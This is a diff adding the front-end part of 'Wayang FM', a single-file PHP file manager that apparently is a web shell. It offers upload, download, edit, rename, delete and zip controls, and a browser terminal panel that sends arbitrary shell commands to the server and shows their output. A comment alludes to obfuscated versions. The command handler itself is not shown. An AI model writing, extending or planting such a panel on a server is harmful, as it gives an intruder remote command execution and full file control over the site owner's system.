+          <button type="button" class="btn icon" id="v-list" title="List view"><?php echo ico('i-list', '', 18); ?></button>
+          <button type="button" class="btn icon" id="v-grid" title="Grid view"><?php echo ico('i-grid', '', 18); ?></button>
+        </div>
+      </div>
+
+      <div class="toolform" id="form-folder" hidden>
+        <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>">
+          <input type="hidden" name="action" value="mkdir">
+          <input type="text" name="name" placeholder="folder name" required>
+          <button type="submit" class="btn gold"><?php echo ico('i-check', '', 15); ?> Create Folder</button>
+        </form>
+      </div>
+
+      <!-- New File form (no obfuscation) -->
+      <div class="toolform" id="form-file" hidden>
+        <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>">
+          <input type="hidden" name="action" value="newfile">
+          <input type="text" name="name" placeholder="filename.txt" required>
+          <textarea name="content" rows="8" placeholder="File content..." style="width:100%;background:var(--bg);color:var(--ink);border:1px solid var(--line2);border-radius:9px;padding:8px 11px;font-size:13.5px;font-family:inherit;"></textarea>
+          <button type="submit" class="btn gold" style="margin-top:8px;"><?php echo ico('i-check', '', 15); ?> Create File</button>
+        </form>
+      </div>
+
+      <div class="toolform" id="form-upload" hidden>
+        <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" enctype="multipart/form-data">
+          <input type="hidden" name="action" value="upload">
+          <input type="file" name="upfile[]" multiple required>
+          <button type="submit" class="btn gold"><?php echo ico('i-upload', '', 15); ?> Upload</button>
+        </form>
+      </div>
+
+      <!-- TERMINAL -->
+      <div class="term" id="termpanel" hidden data-cwd="<?php echo htmlspecialchars($current); ?>">
+        <div class="term-head">
+          <span class="term-title"><?php echo ico('i-term', '', 15); ?> Terminal</span>
+          <span class="term-cwd" id="termcwd"></span>
+          <button type="button" class="btn sm" id="termclear" title="Clear output"><?php echo ico('i-x', '', 14); ?> Clear</button>
+          <button type="button" class="btn sm red" id="termclose" title="Close terminal"><?php echo ico('i-x', '', 14); ?></button>
+        </div>
+        <div class="term-body" id="termout"></div>
+        <form class="term-input" id="termform" autocomplete="off">
+          <span class="term-prompt" id="termprompt"></span>
+          <input type="text" id="termcmd" placeholder="Type command then Enter..." autocomplete="off" spellcheck="false">
+          <button type="submit" class="btn gold">Run</button>
+        </form>
+      </div>
+
+      <div class="filelist list" id="filelist">
+        <div class="listhead">
+          <div></div>
+          <div>Name</div>
+          <div class="fsize">Size</div>
+          <div class="ftime">Modified</div>
+          <div class="right">Actions</div>
+        </div>
+
+        <div class="fitem fitem-parent dir" data-name=".." data-href="<?php echo htmlspecialchars($parentUrl); ?>">
+          <div class="fico"><?php echo ico('i-up', 'c-folder', 20); ?></div>
+          <div class="fname"><a href="<?php echo htmlspecialchars($parentUrl); ?>" title="Go to parent directory">.. (parent)</a></div>
+          <div class="fsize"></div>
+          <div class="ftime"></div>
+          <div class="facts"></div>
+        </div>
+
+        <?php if (count($items) === 0) { ?>
+          <div class="empty"><?php echo ico('i-folder', '', 40); ?> Empty – like Monday morning thoughts.</div>
+        <?php } ?>
+
+        <?php foreach ($items as $it) {
+          $ic = file_icon($it['name'], $it['is_dir']);
+          $childUrl = '';
+          if ($it['is_dir']) {
+              $childAbs = $current . DIRECTORY_SEPARATOR . $it['name'];
+              $childRel = ($rel !== '') ? $rel . '/' . $it['name'] : $it['name'];
+              $childUrl = dir_param($childRel, $childAbs, $root);
+          }
+        ?>
+          <div class="fitem<?php echo $it['is_dir'] ? ' dir' : ''; ?>" data-name="<?php echo htmlspecialchars($it['name']); ?>"<?php if ($it['is_dir']) { ?> data-href="<?php echo htmlspecialchars($childUrl); ?>"<?php } ?>>
+            <div class="fico"><?php echo ico($ic[0], $ic[1], 20); ?></div>
+            <div class="fname">
+              <?php if ($it['is_dir']) { ?>
+                <a href="<?php echo htmlspecialchars($childUrl); ?>"><?php echo htmlspecialchars($it['name']); ?></a>
+              <?php } else { ?>
+                <?php echo htmlspecialchars($it['name']); ?>
+              <?php } ?>
+            </div>
+            <div class="fsize"><?php echo $it['is_dir'] ? '—' : human_size($it['size']); ?></div>
+            <div class="ftime"><?php echo date('d/m/Y H:i', $it['time']); ?></div>
+            <div class="facts">
+              <?php if (!$it['is_dir']) { ?>
+                <a class="btn sm" title="Download" href="<?php echo htmlspecialchars($currentUrl . '&download=' . base64_encode($it['name'])); ?>"><?php echo ico('i-download', '', 15); ?></a>
+                <?php if (is_editable($it['name'], $editableExt)) { ?>
+                  <a class="btn sm" title="Edit" href="<?php echo htmlspecialchars($currentUrl . '&edit=' . base64_encode($it['name'])); ?>"><?php echo ico('i-edit', '', 15); ?></a>
+                <?php } ?>
+              <?php } ?>
+              <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" style="display:inline">
+                <input type="hidden" name="action" value="zip">
+                <input type="hidden" name="name" value="<?php echo htmlspecialchars($it['name']); ?>">
+                <button type="submit" class="btn sm" title="Zip"><?php echo ico('i-archive', '', 15); ?></button>
+              </form>
+              <?php if (!$it['is_dir'] && strtolower(pathinfo($it['name'], PATHINFO_EXTENSION)) === 'zip') { ?>
+                <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" style="display:inline">
+                  <input type="hidden" name="action" value="unzip">
+                  <input type="hidden" name="name" value="<?php echo htmlspecialchars($it['name']); ?>">
+                  <button type="submit" class="btn sm" title="Unzip"><?php echo ico('i-unzip', '', 15); ?></button>
+                </form>
+              <?php } ?>
+              <button type="button" class="btn sm" title="Rename" onclick="rn('<?php echo htmlspecialchars(addslashes($it['name'])); ?>')"><?php echo ico('i-rename', '', 15); ?></button>
+              <form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" class="delf" style="display:inline">
+                <input type="hidden" name="action" value="delete">
+                <input type="hidden" name="name" value="<?php echo htmlspecialchars($it['name']); ?>">
+                <button type="submit" class="btn sm red" title="Delete"><?php echo ico('i-trash', '', 15); ?></button>
+              </form>
+            </div>
+          </div>
+        <?php } ?>
+      </div>
+
+    <?php } ?>
+
+    <footer>Built with <b>Wayang FM</b> · PHP <?php echo phpversion(); ?> · and a cup of coffee.</footer>
+
+  </main>
+</div>
+
+<form method="post" action="<?php echo htmlspecialchars($currentUrl); ?>" id="rnform" style="display:none;">
+  <input type="hidden" name="action" value="rename">
+  <input type="hidden" name="old" id="rnold">
+  <input type="hidden" name="new" id="rnnew">
+</form>
+
+<script>
+function svgUse(id){
+  var ns = 'http://www.w3.org/2000/svg';
+  var svg = document.createElementNS(ns, 'svg');
+  svg.setAttribute('class', 'i');
+  svg.setAttribute('aria-hidden', 'true');
+  var use = document.createElementNS(ns, 'use');
+  use.setAttribute('href', '#' + id);
+  svg.appendChild(use);
+  return svg;
+}
+function wfmModal(opts){
+  var ov = document.createElement('div'); ov.className = 'wfm-overlay';
+  var m = document.createElement('div'); m.className = 'wfm-modal';
+  var t = document.createElement('div'); t.className = 'mm-title';
+  if (opts.icon) { t.appendChild(svgUse(opts.icon)); }
+  var ts = document.createElement('span'); ts.textContent = opts.title || '';
+  t.appendChild(ts); m.appendChild(t);
+  if (opts.msg) {
+    var p = document.createElement('p'); p.className = 'mm-msg'; p.textContent = opts.msg;
+    m.appendChild(p);
+  }
+  var inp = null;
+  if (opts.input) {
+    inp = document.createElement('input'); inp.className = 'mm-input'; inp.type = 'text';
+    inp.value = opts.value || ''; m.appendChild(inp);
+  }
+  var acts = document.createElement('div'); acts.className = 'mm-actions';
+  var okBtn = document.createElement('button'); okBtn.className = 'btn gold';
+  okBtn.textContent = opts.okLabel || 'OK';
+  if (opts.danger) { okBtn.classList.remove('gold'); okBtn.classList.add('red'); }
+  var cancelBtn = document.createElement('button'); cancelBtn.className = 'btn';
+  cancelBtn.textContent = opts.cancelLabel || 'Cancel';
+  acts.appendChild(cancelBtn); acts.appendChild(okBtn);
+  m.appendChild(acts); ov.appendChild(m);
+  document.body.appendChild(ov);
+  requestAnimationFrame(function(){ ov.classList.add('show'); });
+  var closed = false;
+  function done(result){
+    if (closed) return; closed = true;
+    document.removeEventListener('keydown', escFn);
+    ov.classList.remove('show');
+    setTimeout(function(){ ov.remove(); }, 200);
+    if (opts.onDone) { opts.onDone(result); }
+  }
+  var escFn = function(e){ if (e.key === 'Escape') { done(null); } };
+  document.addEventListener('keydown', escFn);
+  cancelBtn.addEventListener('click', function(){ done(null); });
+  okBtn.addEventListener('click', function(){ done(inp ? inp.value : true); });
+  if (inp) {
+    inp.addEventListener('keydown', function(e){
+      if (e.key === 'Enter') { done(inp.value); }
+      if (e.key === 'Escape') { done(null); }
+    });
+  }
+  ov.addEventListener('click', function(e){ if (e.target === ov) { done(null); } });
+  if (inp) { setTimeout(function(){ inp.focus(); inp.select(); }, 60); }
+  return ov;
+}
+function rn(name){
+  wfmModal({
+    title: 'Rename',
+    icon: 'i-rename',
+    msg: 'New name for this item:',
+    input: true,
+    value: name,
+    okLabel: 'Save',
+    onDone: function(nw){
+      if (nw && nw !== name) {
+        document.getElementById('rnold').value = name;
+        document.getElementById('rnnew').value = nw;
+        document.getElementById('rnform').submit();
+      }
+    }
+  });
+}
+document.addEventListener('submit', function(e){
+  var f = e.target;
+  if (f && f.classList && f.classList.contains('delf')) {
+    e.preventDefault();
+    var nm = '';
+    var ni = f.querySelector('input[name=name]');
+    if (ni) { nm = ni.value; }
+    wfmModal({
+      title: 'Delete Item',
+      icon: 'i-alert',
+      msg: 'Are you sure you want to delete "' + nm + '"? This cannot be undone.',
+      danger: true,
+      okLabel: 'Delete',
+      onDone: function(r){ if (r) { f.submit(); } }
+    });
+  }
+});
+(function(){
+  var list = document.getElementById('filelist');
+
+  if (list) {
+    list.addEventListener('click', function(ev){
+      var t = ev.target;
+      if (t.closest && (t.closest('.facts') || t.closest('a.btn') || t.closest('button') || t.closest('form'))) return;
+      var row = t.closest ? t.closest('.fitem.dir') : null;
+      if (row && row.getAttribute('data-href')) {
+        location.href = row.getAttribute('data-href');
+      }
+    });
+  }
+
+  // --- TERMINAL ---
+  var tPanel = document.getElementById('termpanel');
+  var tBtn = document.getElementById('t-term');
+  var tOut = document.getElementById('termout');
+  var tForm = document.getElementById('termform');
+  var tIn = document.getElementById('termcmd');
+  var tCwd = document.getElementById('termcwd');
+  var tPrompt = document.getElementById('termprompt');
+  var tClear = document.getElementById('termclear');
+  var tClose = document.getElementById('termclose');
+
+  var currentDir = <?php echo json_encode($rel); ?>;
+  var cwd = tPanel ? (tPanel.getAttribute('data-cwd') || '') : '';
+  var hist = [];
+  var hIdx = -1;
+  var busy = false;
+
+  function promptText(p) {
+    if (!p) return '>';
+    if (/^[A-Za-z]:[\\\/]??$/.test(p)) {
+      return p.replace(/[\\\/]+$/, '') + '\\>';
+    }
+    var b = p.replace(/[\\\/]+$/, '');
+    var parts = b.split(/[\\\/]/);
+    return (parts[parts.length - 1] || b) + '>';
+  }
+
+  function setPrompt() {
+    if (tCwd) {
+      tCwd.textContent = cwd;
+      tCwd.title = cwd;
+    }
+    if (tPrompt) {
+      tPrompt.textContent = promptText(cwd) + ' ';
+    }
+  }
+
+  function line(txt, cls) {
+    var pre = document.createElement('pre');
+    if (cls) pre.className = cls;
+    pre.textContent = txt;
+    tOut.appendChild(pre);
+    tOut.scrollTop = tOut.scrollHeight;
+  }
+
+  function send(cmd) {
+    line(promptText(cwd) + ' ' + cmd, 'cmdline');
+    busy = true;
+    var fd = new URLSearchParams();
+    fd.append('action', 'term');
+    fd.append('cmd', cmd);
+    fd.append('cwd', cwd);
+    
+    fetch(location.pathname + location.search, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8' },
+      body: fd.toString()
+    })
+    .then(function(r) { return r.json(); })
+    .then(function(j) {
+      if (j.out) line(j.out);
+      if (j.cwd && j.cwd !== cwd) {
+        cwd = j.cwd;
+        setPrompt();
+      }
+      if (j.code !== 0 && j.code !== undefined) {
+        line('[exit code ' + j.code + ']', 'err');
+      }
+      busy = false;
+      if (j.code === 0 && j.cwd && j.dir !== undefined && j.dir !== null && j.dir !== currentDir) {
+        location.href = '?dir=' + encodeURIComponent(j.dir);
+      }
+    })
+    .catch(function(e) {
+      line('Connection error: ' + e, 'err');
+      busy = false;
+    });
+  }
+
+  function toggleTerm(show) {
+    if (!tPanel) return;
+    tPanel.hidden = !show;
+    if (tBtn) tBtn.classList.toggle('on', show);
+    if (show) { setPrompt(); tIn.focus(); }
+  }
+
+  if (tBtn) {
+    tBtn.addEventListener('click', function() {
+      toggleTerm(tPanel.hidden);
+    });
+  }
+
+  if (tClose) {
+    tClose.addEventListener('click', function() { toggleTerm(false); });
+  }
+
+  if (tClear) {
+    tClear.addEventListener('click', function() {
+      tOut.innerHTML = '';
+      tIn.focus();
+    });
+  }
+
+  if (tForm) {
+    tForm.addEventListener('submit', function(e) {
+      e.preventDefault();
+      if (busy) return;
+      var v = tIn.value;
+      tIn.value = '';
+      if (!v.trim()) return;
+      var low = v.trim().toLowerCase();
+      if (low === 'clear' || low === 'cls') {
+        tOut.innerHTML = '';
+        return;
+      }
+      if (low === 'exit') {
+        toggleTerm(false);
+        return;
+      }
+      hist.push(v);
+      hIdx = hist.length;
+      send(v.trim());
+    });
+  }
+
+  if (tIn) {
+    tIn.addEventListener('keydown', function(e) {
+      if (e.key === 'ArrowUp') {
+        e.preventDefault();
+        if (hIdx > 0) {
+          hIdx--;
+          tIn.value = hist[hIdx];
+        }
+      } else if (e.key === 'ArrowDown') {
+        e.preventDefault();
+        if (hIdx < hist.length - 1) {
+          hIdx++;
+          tIn.value = hist[hIdx];
+        } else {
+          hIdx = hist.length;
+          tIn.value = '';
+        }
+      }
+    });
+  }
+
+  function setView(v){
+    if(!list) return;
+    list.classList.remove('list','grid');
+    list.classList.add(v);
+    document.body.classList.remove('view-list','view-grid');
+    document.body.classList.add('view-' + v);
+    var li = document.getElementById('v-list'), gr = document.getElementById('v-grid');
+    if(li && gr){ li.classList.toggle('on', v==='list'); gr.classList.toggle('on', v==='grid'); }
+    try{ localStorage.setItem('wfm-view', v); }catch(e){}
+  }
+  var saved = 'list';
+  try{ saved = localStorage.getItem('wfm-view') || 'list'; }catch(e){}
+  setView(saved);
+  var li = document.getElementById('v-list'), gr = document.getElementById('v-grid');
+  if(li) li.addEventListener('click', function(){ setView('list'); });
+  if(gr) gr.addEventListener('click', function(){ setView('grid'); });
+
+  var q = document.getElementById('q');
+  if(q && list){
+    q.addEventListener('input', function(){
+      var t = q.value.trim().toLowerCase();
+      var items = list.querySelectorAll('.fitem:not(.fitem-parent)');
+      items.forEach(function(el){
+        var n = (el.getAttribute('data-name') || '').toLowerCase();
+        el.style.display = (!t || n.indexOf(t) !== -1) ? '' : 'none';
+      });
+    });
+  }
+
+  var forms = {folder:'form-folder', file:'form-file', upload:'form-upload'};
+  function toggleForm(id){
+    Object.keys(forms).forEach(function(k){
+      var el = document.getElementById(forms[k]);
+      if(el) el.hidden = (forms[k] !== id);
+    });
+  }
+  ['folder','file','upload'].forEach(function(k){
+    var b = document.getElementById('t-' + k);
+    if(b) b.addEventListener('click', function(){ toggleForm(forms[k]); });
+  });
+})();
+</script>
+</body>
+</html>
